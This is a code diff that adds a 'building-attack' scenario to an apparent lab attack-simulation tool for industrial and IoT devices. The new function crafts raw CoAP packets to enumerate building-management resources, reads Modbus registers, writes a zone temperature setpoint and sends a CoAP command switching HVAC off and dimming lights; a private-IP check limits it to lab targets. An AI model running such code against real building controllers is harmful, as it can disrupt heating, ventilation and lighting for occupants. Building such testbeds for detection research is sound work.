@@ -54,6 +54,11 @@ SCENARIOS: dict[str, ScenarioSpec] = {
         requires="industrial-plc",
         description="Reads Modbus coils/registers and FTP files, then alters PLC setpoint register",
     ),
+    "building-attack": ScenarioSpec(
+        name="building-attack",
+        requires="building-controller",
+        description="Discovers CoAP BMS resources and Modbus state, then writes a zone control change",
+    ),
 }
 
 DEFAULT_WORDLIST: list[tuple[str, str]] = [
@@ -594,6 +599,101 @@ def run_plc_tamper(
     return results
 
 
+def _coap_build(code: int, msg_id: int, segments: list[str], payload: bytes = b"") -> bytes:
+    out = bytearray(bytes([(1 << 6), code]) + struct.pack(">H", msg_id))
+    prev = 0
+    for seg in segments:
+        raw = seg.encode("utf-8")
+        delta = 11 - prev
+        prev = 11
+        out.append((delta << 4) | len(raw))
+        out.extend(raw)
+    if payload:
+        out.append(0xFF)
+        out.extend(payload)
+    return bytes(out)
+
+
+def _coap_exchange(ip: str, port: int, packet: bytes, timeout: float = 4.0) -> tuple[int, bytes]:
+    ensure_private_ip(ip)
+    with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as sock:
+        sock.settimeout(timeout)
+        sock.sendto(packet, (ip, port))
+        resp, _ = sock.recvfrom(2048)
+    code = resp[1] if len(resp) >= 2 else 0
+    marker = resp.find(b"\xff")
+    payload = resp[marker + 1 :] if marker != -1 else b""
+    return code, payload
+
+
+def run_building_attack(
+    targets: list[dict[str, Any]], creds_override: tuple[str, str] | None = None
+) -> list[dict[str, Any]]:
+    del creds_override
+    target = find_target(targets, "building-controller")
+    ip = ensure_private_ip(str(target["lab_ip"]))
+    coap_port = _port_of(target, "coap", 5683)
+    modbus_port = _port_of(target, "modbus", 502)
+    results: list[dict[str, Any]] = []
+
+    try:
+        code, payload = _coap_exchange(ip, coap_port, _coap_build(1, 101, [".well-known", "core"]))
+        _step(
+            results,
+            f"CoAP GET /.well-known/core ({ip}:{coap_port})",
+            code == 0x45,
+            f"CoAP 2.05 ({len(payload)} bytes)" if code == 0x45 else f"CoAP code 0x{code:02x}",
+        )
+    except Exception as exc:
+        _step(results, f"CoAP GET /.well-known/core ({ip}:{coap_port})", False, str(exc))
+
+    try:
+        code, payload = _coap_exchange(ip, coap_port, _coap_build(1, 102, ["status"]))
+        _step(
+            results,
+            f"CoAP GET /status ({ip}:{coap_port})",
+            code == 0x45,
+            payload.decode("utf-8", errors="replace")[:55] if code == 0x45 else f"CoAP code 0x{code:02x}",
+        )
+    except Exception as exc:
+        _step(results, f"CoAP GET /status ({ip}:{coap_port})", False, str(exc))
+
+    try:
+        with socket.create_connection((ip, modbus_port), timeout=4.0) as sock:
+            r1 = _modbus_exchange(sock, 1, struct.pack(">BHH", 3, 0, 3))
+            r1_ok = len(r1) >= 9 and not (r1[7] & 0x80)
+            _step(
+                results,
+                "Modbus FC3 read BMS registers",
+                r1_ok,
+                f"OK ({len(r1)} bytes)" if r1_ok else f"Modbus exception 0x{r1[8]:02x}",
+            )
+            w1 = _modbus_exchange(sock, 2, struct.pack(">BHH", 6, 2, 285))
+            w1_ok = len(w1) >= 12 and not (w1[7] & 0x80)
+            _step(
+                results,
+                "Modbus FC6 write zone temp=28.5C",
+                w1_ok,
+                "write accepted" if w1_ok else f"Modbus exception 0x{w1[8]:02x}" if len(w1) >= 9 else "short reply",
+            )
+    except Exception as exc:
+        _step(results, f"Modbus BMS probe ({ip}:{modbus_port})", False, str(exc))
+
+    try:
+        code, payload = _coap_exchange(
+            ip, coap_port, _coap_build(3, 103, ["control"], b'{"lighting_pct":15,"hvac_enable":false}')
+        )
+        _step(
+            results,
+            "CoAP PUT /control (lighting=15%, hvac=off)",
+            code == 0x44,
+            "2.04 Changed" if code == 0x44 else f"CoAP rejected 0x{code:02x} ({payload.decode('utf-8', 'replace')[:30]})",
+        )
+    except Exception as exc:
+        _step(results, "CoAP PUT /control", False, str(exc))
+    return results
+
+
 SCENARIO_RUNNERS = {
     "benign": run_benign,
     "recon": run_recon,
@@ -601,6 +701,7 @@ SCENARIO_RUNNERS = {
     "telnet-botnet": run_telnet_botnet,
     "ssh-intrusion": run_ssh_intrusion,
     "plc-tamper": run_plc_tamper,
+    "building-attack": run_building_attack,
 }
 
 
@@ -682,6 +783,7 @@ SCENARIO_STAGE_LABEL: dict[str, str] = {
     "telnet-botnet": "intrusion",
     "ssh-intrusion": "intrusion",
     "plc-tamper": "manipulation",
+    "building-attack": "manipulation",
 }
 
 
